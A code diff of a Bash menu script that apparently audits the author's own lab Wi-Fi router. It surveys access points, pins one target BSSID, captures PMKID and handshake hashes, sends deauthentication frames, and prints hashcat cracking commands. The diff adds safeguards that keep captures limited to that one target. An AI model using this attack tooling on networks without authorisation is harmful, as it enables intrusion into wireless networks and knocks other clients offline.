@@ -9,50 +9,127 @@
 # Usage:
 #   sudo ./wifi-audit-menu.sh --ssid LAB_WIFI_ROUTER_2.4
 #   sudo ./wifi-audit-menu.sh --bssid 02:00:5E:10:00:A1 --chan 1 --seconds 40
-#   sudo ./wifi-audit-menu.sh --ssid NAME --out ~/captures --iface wlan0mon --no-scan
+#   ./wifi-audit-menu.sh --parse-csv survey-01.csv --ssid LAB_WIFI_ROUTER_2.4   # offline, no radio
 #
 # Options:
-#   --ssid ESSid      target by name (EXACT match required; ambiguous matches abort)
+#   --ssid ESSid      target by name (EXACT column-14 match; ambiguous matches abort)
 #   --bssid MAC       target by MAC - preferred, it cannot be ambiguous
 #   --chan N          2.4 GHz channel to lock (default 1)
 #   --iface NAME      monitor interface to use/create (default: auto)
 #   --seconds N       survey window (default 35)
-#   --out DIR         where captures/hashes go (default ./captures)
+#   --out DIR         where scoped hashes go (default ~/captures); vetted, owner-only
+#   --keep-raw        also retain the CHANNEL-WIDE pcap (contains neighbours' frames)
 #   --no-scan         skip recon, reuse the last survey (needs a prior run)
 #   --auto N          run option N immediately and exit (for scripting)
+#   --parse-csv FILE  offline mode: resolve the target from a saved airodump CSV, print
+#                     the verdict, and exit. No radio, no root needed. Used by the tests.
 #
 # Safety:
-#   - refuses every active attack until the target is pinned to one BSSID
+#   - refuses every active attack until the target is pinned to exactly one BSSID
 #   - hashes are filtered to the pinned BSSID (field 4 of a 22000 line) before saving
+#   - raw captures stay in the 0700 temp dir unless --keep-raw is given
 #   - deauth is offered UNICAST first; broadcast drops all clients including this Mac
-#   - cracking runs on the host GPU: the guest has no OpenCL device, so this prints the
-#     scp + hashcat commands instead of wasting emulated CPU cycles
+#   - file creation goes through the sibling script's hardened save_out/check_outdir
+#     (canonicalized OUTDIR, entropy-suffixed names, O_EXCL, chown -h), so this script
+#     has exactly one implementation of that logic, not two drifting apart
+#   - cracking runs on the host GPU: the guest has no OpenCL device
 set -u
 umask 077
 
 SSID=""; BSSID=""; CHAN=1; SECS=35; OUTDIR="$HOME/captures"; IFACE=""; MON=""
-NO_SCAN=0; AUTO=""; MON_MADE_BY_US=0; RESUME_CSV=""; KEEP_RAW=0; NM_WAS=0
+NO_SCAN=0; AUTO=""; MON_MADE_BY_US=0; RESUME_CSV=""; KEEP_RAW=0; NM_WAS=0; PARSE_CSV=""
 while [ $# -gt 0 ]; do
   case "$1" in
-    --ssid)    SSID="${2:-}"; shift 2 ;;
-    --bssid)   BSSID="${2:-}"; shift 2 ;;
-    --chan)    CHAN="${2:-1}"; shift 2 ;;
-    --iface)   IFACE="${2:-}"; shift 2 ;;
-    --seconds) SECS="${2:-35}"; shift 2 ;;
-    --out)     OUTDIR="${2:-}"; shift 2 ;;
-    --no-scan) NO_SCAN=1; shift ;;
-    --keep-raw) KEEP_RAW=1; shift ;;
-    --auto)    AUTO="${2:-}"; shift 2 ;;
-    -h|--help) awk 'NR>1 && /^set -u/{exit} {print}' "$0"; exit 0 ;;
+    --ssid)      SSID="${2:-}"; shift 2 ;;
+    --bssid)     BSSID="${2:-}"; shift 2 ;;
+    --chan)      CHAN="${2:-1}"; shift 2 ;;
+    --iface)     IFACE="${2:-}"; shift 2 ;;
+    --seconds)   SECS="${2:-35}"; shift 2 ;;
+    --out)       OUTDIR="${2:-}"; shift 2 ;;
+    --keep-raw)  KEEP_RAW=1; shift ;;
+    --no-scan)   NO_SCAN=1; shift ;;
+    --auto)      AUTO="${2:-}"; shift 2 ;;
+    --parse-csv) PARSE_CSV="${2:-}"; shift 2 ;;
+    -h|--help)   awk 'NR>1 && /^set -u/{exit} {print}' "$0"; exit 0 ;;
     *) echo "unknown arg: $1" >&2; exit 2 ;;
   esac
 done
 
-[ "$(id -u)" = 0 ] || { echo "run as root (needs monitor mode + injection)" >&2; exit 1; }
-WORK="$(mktemp -d)"; CSV="$WORK/survey-01.csv"
+SELF_DIR="$(cd -- "$(dirname "$0")" 2>/dev/null && pwd -P)"
+HELPERS="$SELF_DIR/kali-wifi-passthrough-check.sh"
+[ -f "$HELPERS" ] || { echo "needs its sibling script: $HELPERS" >&2; exit 1; }
+# One implementation of hardened output handling, shared with the check script and
+# with bin/test-save-out.sh. If the banners move, this fails loudly instead of silently.
+eval "$(awk '/>>> out-helpers/,/<<< out-helpers/' "$HELPERS")" || exit 1
+
 say()  { printf '%s\n' "$*"; }
 dim()  { printf '       %s\n' "$*"; }
 hdr()  { printf '\n\033[1m%s\033[0m\n' "$*"; }
+
+# ---------------------------------------------------------------- target resolution
+# Reads an airodump CSV (with the AP/STA section tags this script adds) and prints the
+# BSSID(s) whose ESSID COLUMN equals the requested name exactly. Column 14, one leading
+# space and trailing fill stripped; no substring matching anywhere, because a neighbour
+# echoing your SSID prefix must never become your target.
+resolve_from_rows() {
+  awk -F, -v s="$1" '
+    $1 == "AP" {
+      e = $15; sub(/^ /, "", e); sub(/ +$/, "", e)
+      if (e == s) print $2
+    }' "$2" | sort -u
+}
+# rows are tagged "AP,"/"STA," by the section parser, so the ESSID column shifts by one
+build_rows() {
+  awk -F, '
+    BEGIN { sec="none" }
+    /^BSSID,/            { sec="ap";  next }
+    /^Station MAC,/      { sec="sta"; next }
+    /^[[:space:]]*$/     { next }
+    sec=="ap"  { print "AP," $0 }
+    sec=="sta" { print "STA," $0 }
+  ' "$1"
+}
+sta_of() {
+  awk -F, -v b="$1" '$1=="STA" { r=$0; sub(/^STA,/, "", r)
+    if (index(tolower(r), tolower(b)) > 0) print $2 }' "$WORK/rows" | sort -u
+}
+
+# Validate --bssid shape HERE, before the offline early-exit and before anything
+# reaches a grep or an attack: a malformed MAC must never become a pattern or a target.
+if [ -n "$BSSID" ]; then
+  BSSID="$(printf '%s' "$BSSID" | tr 'A-F' 'a-f')"
+  case "$BSSID" in
+    ????????????) BSSID="$(printf '%s' "$BSSID" | sed 's/\(..\)/\1:/g; s/:$//')" ;;
+  esac
+  printf '%s' "$BSSID" | grep -qE '^([0-9a-f]{2}:){5}[0-9a-f]{2}$' \
+    || { echo "--bssid must be aa:bb:cc:dd:ee:ff or aabbccddeeff, got '$BSSID'" >&2; exit 2; }
+fi
+
+if [ -n "$PARSE_CSV" ]; then
+  [ -f "$PARSE_CSV" ] || { echo "no such csv: $PARSE_CSV" >&2; exit 2; }
+  WORK="$(mktemp -d)"; trap 'rm -rf "$WORK"' EXIT
+  build_rows "$PARSE_CSV" > "$WORK/rows"
+  if [ -n "$BSSID" ]; then say "pinned: $BSSID"; exit 0; fi
+  [ -n "$SSID" ] || { echo "give --ssid or --bssid" >&2; exit 2; }
+  M="$(resolve_from_rows "$SSID" "$WORK/rows")"
+  N="$(printf '%s\n' "$M" | grep -c ':')"
+  case "$N" in
+    1) say "RESOLVED $SSID -> $(printf '%s\n' "$M" | head -1)"; exit 0 ;;
+    0) say "NO EXACT MATCH for '$SSID'"; exit 1 ;;
+    *) say "AMBIGUOUS: $N BSSIDs advertise '$SSID'"; printf '%s\n' "$M" | sed 's/^/  /'; exit 1 ;;
+  esac
+fi
+
+[ "$(id -u)" = 0 ] || { echo "run as root (needs monitor mode + injection)" >&2; exit 1; }
+need() { command -v "$1" >/dev/null || { echo "missing: $1 (apt install $2)" >&2; exit 1; }; }
+need airodump-ng aircrack-ng; need hcxdumptool hcxdumptool
+need hcxpcapngtool hcxtools; need aireplay-ng aircrack-ng
+
+mkdir -p "$OUTDIR" 2>/dev/null || { echo "cannot create --out '$OUTDIR'" >&2; exit 1; }
+if ! check_outdir "$OUTDIR"; then echo "refusing --out '$OUTDIR'" >&2; exit 1; fi
+OUTDIR="$OUTDIR_RESOLVED"
+
+WORK="$(mktemp -d)"; CSV="$WORK/survey-01.csv"
 cleanup() {
   [ "$MON_MADE_BY_US" = 1 ] && [ -n "$MON" ] && iw dev "$MON" del >/dev/null 2>&1
   # airmon-ng check kill stops NetworkManager; a VM's DHCP lease then expires with
@@ -64,11 +141,6 @@ cleanup() {
   rm -rf "$WORK"
 }
 trap cleanup EXIT
-mkdir -p "$OUTDIR" 2>/dev/null || { echo "cannot create --out '$OUTDIR'" >&2; exit 1; }
-
-need() { command -v "$1" >/dev/null || { echo "missing: $1 (apt install $2)" >&2; exit 1; }; }
-need airodump-ng aircrack-ng; need hcxdumptool hcxdumptool
-need hcxpcapngtool hcxtools; need aireplay-ng aircrack-ng
 
 # ---------------------------------------------------------------- 1. monitor iface
 hdr "1. radio"
@@ -78,7 +150,7 @@ MON="$(iw dev | awk '/Interface /{print $2}' | grep -E 'mon' | head -1)"
 if [ -z "$MON" ] && [ -n "$IFACE" ]; then MON="$IFACE"; fi
 if [ -z "$MON" ]; then
   BASE="$(iw dev | awk '/Interface /{print $2; exit}')"
-  [ -n "$BASE" ] || { echo "no wireless interface at all - is the USB device attached to the VM?" >&2; exit 1; }
+  [ -n "$BASE" ] || { echo "no wireless interface - is the USB device attached to the VM?" >&2; exit 1; }
   airmon-ng start "$BASE" >/dev/null 2>&1
   MON="$(iw dev | awk '/Interface /{print $2}' | grep -E 'mon' | head -1)"
   [ -n "$MON" ] || { MON="mon0"; iw dev "$BASE" interface add "$MON" type monitor >/dev/null 2>&1 && MON_MADE_BY_US=1; }
@@ -104,41 +176,29 @@ else
   wait "$AD" 2>/dev/null
   [ -f "$CSV" ] || { echo "airodump produced no CSV" >&2; exit 1; }
 fi
-
-# AP/STA sections of the CSV, parsed by section not by column index (they drift)
-awk -F, '
-  BEGIN { sec="none" }
-  /^BSSID,/            { sec="ap";  next }
-  /^Station MAC,/      { sec="sta"; next }
-  /^[[:space:]]*$/     { next }
-  sec=="ap"  { print "AP," $0 }
-  sec=="sta" { print "STA," $0 }
-' "$CSV" > "$WORK/rows"
+build_rows "$CSV" > "$WORK/rows"
 
 # ---------------------------------------------------------------- 3. pin the target
 hdr "3. target"
 CAND=""
 if [ -n "$BSSID" ]; then
-  MACN="$(printf '%s' "$BSSID" | tr -d ':-' | tr 'A-F' 'a-f')"
-  CAND="$(grep -i "^AP,$BSSID," "$WORK/rows" | head -1 | cut -d, -f2)"
-  [ -n "$CAND" ] || CAND="$BSSID"
-  say "pinned by --bssid: $CAND"
+  # exact column comparison, not a regex over the row: a MAC containing regex
+  # metacharacters must never become a pattern
+  CAND="$(awk -F, -v b="$BSSID" '$1=="AP" && tolower($2)==b {print $2; exit}' "$WORK/rows")"
+  if [ -z "$CAND" ]; then
+    CAND="$BSSID"
+    warn "pinned BSSID not seen in this survey; proceeding on your word"
+  else
+    say "pinned by --bssid: $CAND"
+  fi
 elif [ -n "$SSID" ]; then
-  # exact ESSID equality on a trimmed field, AP section only, no substring matching:
-  # "LAB_WIFI_2.4" is a neighbour and a substring match would attack it instead
-  CAND="$(awk -F, -v s="$SSID" '
-    $1=="AP" {
-      line=$0; sub(/^AP,/, "", line)
-      n=split(line, f, ",")
-      for (i=1;i<=n;i++) { gsub(/^ +| +$/,"",f[i])
-        if (f[i]==s) { print f[1]; break } }
-    }' "$WORK/rows" | sort -u)"
+  CAND="$(resolve_from_rows "$SSID" "$WORK/rows")"
   NC="$(printf '%s\n' "$CAND" | grep -c ':')"
   case "$NC" in
-    1) say "resolved '$SSID' -> $CAND" ;;
+    1) CAND="$(printf '%s\n' "$CAND" | head -1)"; say "resolved '$SSID' -> $CAND" ;;
     0) echo "
 No AP with ESSID exactly '$SSID' in this survey. Names seen:"
-       awk -F, '$1=="AP"{print}' "$WORK/rows" | cut -d, -f2- | sed 's/^/  /'
+       awk -F, '$1=="AP"{print "  " $2 "  " $15}' "$WORK/rows" | sed 's/  *$//'
        exit 1 ;;
     *) echo "
 '$SSID' matched $NC BSSIDs - refusing to guess which one is yours:"
@@ -149,28 +209,22 @@ No AP with ESSID exactly '$SSID' in this survey. Names seen:"
 else
   echo "give me --ssid or --bssid" >&2; exit 2
 fi
-TARGET_ROW="$(grep -i "^AP,$CAND," "$WORK/rows" | head -1 | sed 's/^AP,//')"
-# capability tokens, read positionally-independent because airodump's columns drift
+TARGET_ROW="$(awk -F, -v b="$CAND" '$1=="AP" && tolower($2)==tolower(b) {print; exit}' "$WORK/rows" | sed 's/^AP,//')"
 PRIV="$(printf '%s' "$TARGET_ROW" | tr ',' '\n' | sed 's/^ *//;s/ *$//' | grep -m1 -E '^(WPA2|WPA3|WPA|OPN|WEPA|OPEN)$')"
 CIPH="$(printf '%s' "$TARGET_ROW" | tr ',' '\n' | sed 's/^ *//;s/ *$//' | grep -m1 -E '^(CCMP|TKIP|WRD|WEP104|NONE)$')"
 AKM="$(printf '%s'  "$TARGET_ROW" | tr ',' '\n' | sed 's/^ *//;s/ *$//' | grep -m1 -E '^(PSK|SAE|EAP|none|MGT)$')"
 SIGL="$(printf '%s' "$TARGET_ROW" | tr ',' '\n' | sed 's/^ *//;s/ *$//' | grep -m1 -E '^-?[0-9]{2}$')"
-# STA rows: Station MAC is field 2 and the BSSID appears somewhere later; match it
-# anywhere rather than trusting a column index (airoddump's bracketed timestamp varies)
-sta_of() {
-  awk -F, -v b="$1" '$1=="STA" { r=$0; sub(/^STA,/, "", r)
-    if (index(tolower(r), tolower(b)) > 0) print $2 }' "$WORK/rows" | sort -u
-}
 CLIENTS="$(sta_of "$CAND" | grep -c ':')"; CLIENTS="${CLIENTS:-0}"
-say "ESSID     : $(printf '%s' "$TARGET_ROW" | awk -F, '{for(i=1;i<=NF;i++){f=$i;gsub(/^ +| +$/,"",f); if(length(f)>2 && f !~ /^-?[0-9]+$/ && f !~ /^[0-9a-f:]+$/ && f !~ /^(WPA2|WPA3|WPA|OPN|OPEN|WEPA|CCMP|TKIP|PSK|SAE|EAP|none|MGT)$/) {print f; exit}}}')"
+ESSID_SHOWN="$(printf '%s' "$TARGET_ROW" | cut -d, -f14 | sed 's/^ *//;s/ *$//')"
+say "ESSID     : ${ESSID_SHOWN:-?}"
 say "security  : ${PRIV:-?} / ${CIPH:-?} / ${AKM:-?}    signal: ${SIGL:-?} dBm    clients seen: $CLIENTS"
 
 # ---------------------------------------------------------------- 4. WPS + PMF
 hdr "4. advertised capabilities"
 WPS="no"; WOUT=""
 if command -v wash >/dev/null; then
-  # wash prints a fixed table: BSSID  Ch  dBm  WPS  Lck  Vendor  ESSID
-  WOUT="$(timeout 30 wash -i "$MON" -a -2 -n 3 2>/dev/null | grep -i "$CAND" | head -2)"
+  # anchor on the BSSID COLUMN, not a substring grep of the whole line
+  WOUT="$(timeout 30 wash -i "$MON" -a -2 -n 3 2>/dev/null | awk -v b="$CAND" 'tolower($1)==tolower(b)' | head -2)"
   printf '%s' "$WOUT" | grep -qiE 'Yes|v[12]\.0' && WPS="yes"
   say "WPS       : $WPS"
   [ -n "$WOUT" ] && dim "$WOUT"
@@ -178,11 +232,14 @@ else
   say "WPS       : unknown (apt install reaver, which provides wash)"
 fi
 
-MFPC="unknown"; MFPR="unknown"
+# PMF from the TARGET's own beacons/probe responses only. A neighbour's RSN capability
+# must never decide whether deauth is viable against your AP.
+MFPC="unknown"; MFPR="unknown"; RSN=""
 if command -v tshark >/dev/null; then
-  RSN="$(timeout 20 tshark -i "$MON" -Y "wlan.fc.type_subtype==8 || wlan.fc.type_subtype==5" \
-        -T fields -e wlan.rsn.capabilities 2>/dev/null | grep -m1 .)"
-  if [ -n "${RSN:-}" ]; then
+  RSN="$(timeout 20 tshark -i "$MON" \
+        -Y "wlan.bssid == $CAND && (wlan.fc.type_subtype==8 || wlan.fc.type_subtype==5)" \
+        -T fields -e wlan.rsn.capabilities 2>/dev/null | head -1 | cut -d, -f1)"
+  if printf '%s' "$RSN" | grep -qE '^0x[0-9a-fA-F]+$'; then
     v=$((16#${RSN#0x}))
     [ $(( v & 0x40 )) -ne 0 ] && MFPC="yes" || MFPC="no"
     [ $(( v & 0x80 )) -ne 0 ] && MFPR="yes" || MFPR="no"
@@ -190,7 +247,7 @@ if command -v tshark >/dev/null; then
 else
   say "PMF       : not parsed - apt install tshark  (bit 6 = capable, bit 7 = required)"
 fi
-[ "$MFPC" != "unknown" ] && say "PMF       : capable=$MFPC required=$MFPR (RSN cap ${RSN:-n/a})"
+[ "$MFPC" != "unknown" ] && say "PMF       : capable=$MFPC required=$MFPR (RSN cap $RSN of $CAND)"
 
 # ---------------------------------------------------------------- 5. verdict
 hdr "5. what is actually possible here"
@@ -205,14 +262,9 @@ case "$AKM$PRIV" in
   *)     R_PMKID="WPA2-PSK: PMKID may be offered; hcxdumptool also yields M12E2 pairs either way" ;;
 esac
 
-V_CRACK="yes"
-case "$SIGL" in ''|*[!0-9-]*) R_CRACK="signal unknown";; *) R_CRACK="offline dictionary against captured digests" ;; esac
-[ -n "$AKM" ] || R_CRACK="no AKM detected"
-
-V_WPS="no"; [ "$WPS" = "yes" ] && V_WPS="yes"
-R_WPS="AP does not advertise WPS - PIN brute and Pixie Dust are both unavailable"
-[ "$WPS" = "yes" ] && R_WPS="WPS advertised - PIN brute applies; check lockout behaviour first"
-
+V_CRACK="yes"; R_CRACK="offline dictionary against captured digests"
+V_WPS="no"; R_WPS="AP does not advertise WPS - PIN brute and Pixie Dust are both unavailable"
+[ "$WPS" = "yes" ] && { V_WPS="yes"; R_WPS="WPS advertised - PIN brute applies; check lockout behaviour first"; }
 V_LAN="yes"; R_LAN="gateway is reachable through the guest's NAT uplink"
 V_TWIN="yes"; R_TWIN="always constructible; it will steal this Mac's own association"
 
@@ -229,29 +281,30 @@ printf '\n'
 dim "excluded by what the AP advertises, not by tool availability."
 
 # ---------------------------------------------------------------- actions
+# Every capture lands in $WORK first; only the BSSID-scoped hash is saved to --out.
+scope_hashes() {   # $1 = all-hashes file, $2 = destination
+  local macn; macn="$(printf '%s' "$CAND" | tr -d ':-' | tr 'A-F' 'a-f')"
+  awk -F'*' -v m="$macn" '$4 == m' "$1" > "$2" 2>/dev/null
+}
+
 run_pmkid() {
   say "hcxdumptool 75 s on ch $CHAN - transmits association requests, no deauth."
-  dim "the pcap is channel-wide; hashes are filtered to $CAND below."
-  # The raw pcap is channel-wide and holds OTHER networks' crackable frames, so it
-  # lives only in the 0700 temp dir unless --keep-raw was given. Only the scoped hash
-  # is written to --out.
   local o="$OUTDIR/pmkid-$(date -u +%Y%m%dT%H%M%SZ)"
-  local raw="$WORK/raw.pcapng"
-  timeout 75 hcxdumptool -i "$MON" -c "${CHAN}a" -w "$raw" --rds=2 -t 4 >"$o.log" 2>&1
-  hcxpcapngtool -o "$WORK/all.22000" "$raw" >/dev/null 2>&1
-  MACN="$(printf '%s' "$CAND" | tr -d ':-' | tr 'A-F' 'a-f')"
-  awk -F'*' -v m="$MACN" '$4 == m' "$WORK/all.22000" > "$o.22000" 2>/dev/null
-  local kept; kept="$(grep -c '^WPA' "$o.22000" 2>/dev/null)"; kept="${kept:-0}"
-  local all;  all="$(grep -c '^WPA' "$WORK/all.22000" 2>/dev/null)"; all="${all:-0}"
+  timeout 75 hcxdumptool -i "$MON" -c "${CHAN}a" -w "$WORK/raw.pcapng" --rds=2 -t 4 >"$WORK/hcx.log" 2>&1
+  hcxpcapngtool -o "$WORK/all.22000" "$WORK/raw.pcapng" >/dev/null 2>&1
+  scope_hashes "$WORK/all.22000" "$WORK/target.22000"
+  local kept all
+  kept="$(grep -c '^WPA' "$WORK/target.22000" 2>/dev/null)"; kept="${kept:-0}"
+  all="$(grep -c '^WPA' "$WORK/all.22000" 2>/dev/null)"; all="${all:-0}"
   say "digests for the pinned target: $kept (of $all captured; $((all-kept)) discarded as other BSSIDs)"
   if [ "$KEEP_RAW" = 1 ]; then
-    cp "$raw" "$o.pcapng" 2>/dev/null && chmod 600 "$o.pcapng" 2>/dev/null
-    warn "--keep-raw: $o.pcapng is CHANNEL-WIDE (neighbours' frames included)"
+    warn "--keep-raw: saving the CHANNEL-WIDE pcap (contains neighbours' frames)"
+    save_out "$WORK/raw.pcapng" pmkid-channel pcapng
   else
     note "raw channel-wide pcap stays in the temp dir, deleted on exit"
   fi
-  dim "$o.22000"
-  [ "$kept" -gt 0 ] && grep -o 'WPA\*0[12]' "$o.22000" | sort | uniq -c | sed 's/^/       /'
+  save_out "$WORK/target.22000" hash 22000
+  [ "$kept" -gt 0 ] && grep -o 'WPA\*0[12]' "$WORK/target.22000" | sort | uniq -c | sed 's/^/       /'
 }
 
 run_deauth() {
@@ -269,9 +322,17 @@ run_deauth() {
   fi
   say "now capture the reconnect passively:"
   local o="$OUTDIR/handshake-$(date -u +%Y%m%dT%H%M%SZ)"
-  timeout 60 hcxdumptool -i "$MON" -c "${CHAN}a" -w "$o.pcapng" --rds=1 -t 3 >/dev/null 2>&1
-  hcxpcapngtool -o "$o.22000" "$o.pcapng" >/dev/null 2>&1
-  dim "$o.pcapng  $o.22000"
+  timeout 60 hcxdumptool -i "$MON" -c "${CHAN}a" -w "$WORK/raw2.pcapng" --rds=1 -t 3 >"$WORK/hcx2.log" 2>&1
+  hcxpcapngtool -o "$WORK/all2.22000" "$WORK/raw2.pcapng" >/dev/null 2>&1
+  scope_hashes "$WORK/all2.22000" "$WORK/target2.22000"
+  if [ "$KEEP_RAW" = 1 ]; then
+    warn "--keep-raw: saving the CHANNEL-WIDE pcap (contains neighbours' frames)"
+    save_out "$WORK/raw2.pcapng" handshake-channel pcapng
+  else
+    note "raw channel-wide pcap stays in the temp dir, deleted on exit"
+  fi
+  save_out "$WORK/target2.22000" hash 22000
+  dim "scoped hash saved for $CAND"
 }
 
 run_crack() {
@@ -280,7 +341,6 @@ run_crack() {
   dim "scp -r kali@$(ip -4 addr show eth0 2>/dev/null | awk '/inet /{print $2}' | cut -d/ -f1):$OUTDIR/*.22000 ~/devel/cybertoolkit/lab/wifi-pentest/captures/"
   dim "cd ~/devel/cybertoolkit/lab/wifi-pentest"
   dim "hashcat -m 22000 -a 0 captures/<file>.22000 wordlists/rockyou.txt"
-  dim "hashcat -m 22000 -a 0 captures/<file>.22000 wordlists/rockyou.txt -r /opt/homebrew/Cellar/hashcat/8.0.0/rules/best64.rule"
   say "Measured on this M5: 90,592 H/s. rockyou=14.3M keys -> ~2 min. best64 rules -> ~3 h."
   say "rockyou already ran against the earlier digests and found nothing: the PSK is not a dictionary word."
 }
